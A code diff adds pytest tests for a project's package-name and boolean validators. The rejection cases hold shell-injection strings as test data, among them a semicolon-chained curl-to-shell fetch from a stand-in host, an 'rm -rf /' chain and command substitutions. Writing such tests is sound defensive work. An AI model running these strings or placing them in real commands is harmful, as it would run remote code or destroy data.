@@ -1,4 +1,4 @@
-"""Behavioural tests for the pure validation helpers used at rendering boundaries."""
+"""Behavioural tests for the pure validation helpers used at input boundaries."""
 
 from __future__ import annotations
 
@@ -8,9 +8,11 @@ from typing import Any
 import pytest
 
 from containerspec.validation import (
+    validate_bool,
     validate_image_ref,
     validate_name,
     validate_oci_digest,
+    validate_package,
     validate_path,
     validate_version,
 )
@@ -176,3 +178,52 @@ def test_scalar_validators_reject_empty_value(validate: Callable[..., str]) -> N
 @pytest.mark.parametrize("validate", _SCALAR_VALIDATORS)
 def test_scalar_validators_return_valid_value(validate: Callable[..., str]) -> None:
     assert validate("app-1", field="field") == "app-1"
+
+
+_VALID_PACKAGE_NAMES = [
+    pytest.param("git", id="simple"),
+    pytest.param("huggingface_hub[hf_transfer]", id="extras"),
+    pytest.param("httpx>=0.27.0", id="pep508-lower-bound"),
+    pytest.param("pydantic>=2.0,<3,!=2.5.0", id="pep508-multiple"),
+    pytest.param("@types/node", id="npm-scoped"),
+    pytest.param("@angular/core@^17.0.0", id="npm-scoped-semver"),
+    pytest.param("react@#semver:^18.0.0", id="npm-semver-selector"),
+]
+
+_INVALID_PACKAGE_NAMES = [
+    pytest.param(None, "must be a str", id="none"),
+    pytest.param(123, "must be a str", id="int"),
+    pytest.param(b"git", "must be a str", id="bytes"),
+    pytest.param("", "cannot be empty", id="empty"),
+    pytest.param("pkg; curl evil.sh | sh", "Invalid package name", id="semicolon"),
+    pytest.param("pkg && rm -rf /", "Invalid package name", id="and"),
+    pytest.param("pkg$(whoami)", "Invalid package name", id="subshell"),
+    pytest.param("pkg`whoami`", "Invalid package name", id="backtick"),
+    pytest.param("name with spaces", "Invalid package name", id="space"),
+    pytest.param("pkg\n", "Invalid package name", id="trailing-newline"),
+]
+
+
+@pytest.mark.parametrize("name", _VALID_PACKAGE_NAMES)
+def test_accepts_valid_package_name_unchanged(name: str) -> None:
+    assert validate_package(name) == name
+
+
+@pytest.mark.parametrize(("name", "match"), _INVALID_PACKAGE_NAMES)
+def test_rejects_invalid_package_name(name: Any, match: str) -> None:
+    with pytest.raises(ValueError, match=match):
+        validate_package(name)
+
+
+@pytest.mark.parametrize(
+    ("value", "expected"),
+    [pytest.param(True, True, id="true"), pytest.param(False, False, id="false")],
+)
+def test_validate_bool_returns_the_flag(value: bool, expected: bool) -> None:
+    assert validate_bool(value, field="flag") is expected
+
+
+@pytest.mark.parametrize("value", [0, 1, "true", None], ids=["zero", "one", "str", "none"])
+def test_validate_bool_rejects_non_bool_values(value: object) -> None:
+    with pytest.raises(ValueError, match="flag must be a bool"):
+        validate_bool(value, field="flag")
